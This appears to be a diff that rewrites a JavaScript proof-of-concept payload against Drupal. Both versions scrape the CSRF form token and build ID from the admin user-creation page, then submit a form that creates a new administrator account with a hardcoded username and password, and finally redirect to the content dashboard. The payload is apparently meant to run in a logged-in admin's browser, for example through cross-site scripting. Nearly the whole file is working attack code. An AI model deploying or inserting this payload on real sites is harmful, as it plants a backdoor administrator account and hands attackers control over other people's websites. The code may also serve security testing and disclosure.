@@ -1,73 +1,84 @@
-const newAccUser = 'pocuser';               // !!! CHANGE THIS !!!
-const newAccPass = 'M4oslW1mQlm9cLGXyVba';  // !!! CHANGE THIS !!!
-const drupalRoot = '';                      // !!! CHANGE THIS !!!
-const drupalNewUserURL = drupalRoot + '/admin/people/create';
-const drupalDashboardURL = drupalRoot + '/admin/content';
-const req = new XMLHttpRequest();
-req.open('GET', drupalNewUserURL, false);
-req.send(null);
-const formToken = req.responseText.match(/form_token" value="([^"]*?)"/)[1];
-const formBuildId = req.responseText.match(/form_build_id" value="([^"]*?)"/)[1];
-const genRandHex = size => [...Array(size)].map(() => Math.floor(Math.random() * 16).toString(16)).join('');
-const boundary = '-----------------------------' + genRandHex(28);
-const newline = '\r\n';
-const bodyData = boundary + newline +
-  'Content-Disposition: form-data; name="mail"' + newline +
-  newline +
-  newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="name"' + newline +
-  newline +
-  newAccUser + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="pass[pass1]"' + newline +
-  newline +
-  newAccPass + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="pass[pass2]"' + newline +
-  newline +
-  newAccPass + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="status"' + newline +
-  newline +
-  '1' + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="roles[administrator]"' + newline +
-  newline +
-  'administrator' + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="user_picture[0][fids]"' + newline +
-  newline +
-  newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="form_build_id"' + newline +
-  newline +
-  formBuildId + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="form_token"' + newline +
-  newline +
-  formToken + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="form_id"' + newline +
-  newline +
-  'user_register_form' + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="timezone"' + newline +
-  newline +
-  'Europe/Zagreb' + newline +
-  boundary + newline +
-  'Content-Disposition: form-data; name="op"' + newline +
-  newline +
-  'Create new account' + newline +
-  boundary + '--' + newline;
-let bodyDataArray = new Uint8Array(bodyData.length);
-for(let i = 0; i < bodyDataArray.length; i ++) { bodyDataArray[i] = bodyData.charCodeAt(i); };
-req.open('POST', drupalNewUserURL, true);
-req.setRequestHeader('Content-Type', 'multipart\/form-data; boundary=' + boundary.slice(2));
-req.withCredentials = true;
-req.send(new Blob([bodyDataArray]));
-req.onreadystatechange = function() {
-  if (req.readyState == XMLHttpRequest.DONE) {
-    window.location.replace(drupalDashboardURL);
+function displayLogMsg(inputLogMsg) {
+  function formatTime(inputTimeDigit, inputTotalDigits) {
+    return String(inputTimeDigit).padStart(inputTotalDigits, 0);
   }
+  let currentTime = new Date();
+  let currentTimeHr = formatTime(currentTime.getHours(), 2);
+  let currentTimeMin = formatTime(currentTime.getMinutes(), 2);
+  let currentTimeSec = formatTime(currentTime.getSeconds(), 2);
+  let currentTimeMsec = formatTime(currentTime.getMilliseconds(), 3);
+  console.log('[' + `${currentTimeHr}:${currentTimeMin}:${currentTimeSec}.${currentTimeMsec}` + '] ' + inputLogMsg);
 }
+// STEP 1 - REMOVE UNREQUIRED HTML ELEMENTS FROM DOM (E.G. COOKIE CONSENT POPUP)
+async function checkDom() {
+  displayLogMsg('DOM ELEMENTS DELETED');
+  return;
+}
+// STEP 2 - PREPARE EXPLOITATION CONTEXT (E.G. (RE)CONFIGURE COOKIES)
+async function startPoc() {
+  displayLogMsg('STARTING POC');
+  return;
+}
+// STEP 3 - EXECUTE PAYLOAD (HIGH-LEVEL OVERVIEW)
+async function executePayload() {
+  // GET TOKENS (CSRF; BUILD ID)
+  return await getTokens(drupalUriPathNewUser)
+    .then(result => {
+      displayLogMsg('Form token: ' + formToken);
+      displayLogMsg('Form build id: ' + formBuildId);
+      // SEND REQUEST - CREATE NEW USER ACCOUNT
+      createNewUserAccount(formToken, formBuildId);
+    });
+}
+async function getTokens(inputUri) {
+  return await getReponseBody(inputUri)
+    .then(responseBody => {
+      formToken = responseBody.match(/form_token" value="([^"]*?)"/)[1];
+      formBuildId = responseBody.match(/form_build_id" value="([^"]*?)"/)[1];
+    });
+}
+async function getReponseBody(inputUri) {
+  return await fetch(inputUri)
+    .then(response => response.text());
+}
+async function createNewUserAccount(inputFormToken, inputFormBuildId) {
+  const requestData = {
+    'mail': '',
+    'name': newAccountUsername,
+    'pass[pass1]': newAccountPassword,
+    'pass[pass2]': newAccountPassword,
+    'status': '1',
+    'roles[administrator]': 'administrator',
+    'user_picture[0][fids]': '',
+    'form_build_id': inputFormBuildId,
+    'form_token': inputFormToken,
+    'form_id': 'user_register_form',
+    'timezone': newAccountTimezone,
+    'op': 'Create new account'
+  };
+  const requestFormData = new FormData();
+  for(const key in requestData) {
+    requestFormData.append(key, requestData[key]);
+  }
+  displayLogMsg('SENDING REQUEST (CREATE NEW USER ACCOUNT)');
+  fetch(drupalUriPathNewUser, {
+    method: 'POST',
+    body: requestFormData
+  })
+    .then(response => response.text().then(data => {
+      displayLogMsg('   RESPONSE: ' + response.status);
+      window.location.replace(drupalUriPathDashboard);
+    }));
+}
+// HARDCODED VALUES
+const newAccountUsername = 'pocuser';               // !!! CHANGE THIS !!!
+const newAccountPassword = 'M4oslW1mQlm9cLGXyVba';  // !!! CHANGE THIS !!!
+const newAccountTimezone = 'Europe/Zagreb';         // !!! CHANGE THIS !!!
+const drupalUriPathWebRoot = '/';                   // !!! CHANGE THIS !!!
+const drupalUriPathNewUser = drupalUriPathWebRoot + 'admin/people/create';
+const drupalUriPathDashboard = drupalUriPathWebRoot + 'admin/content';
+// START
+checkDom()
+  .then(result => startPoc())
+  .then(result => executePayload());
+// EoF
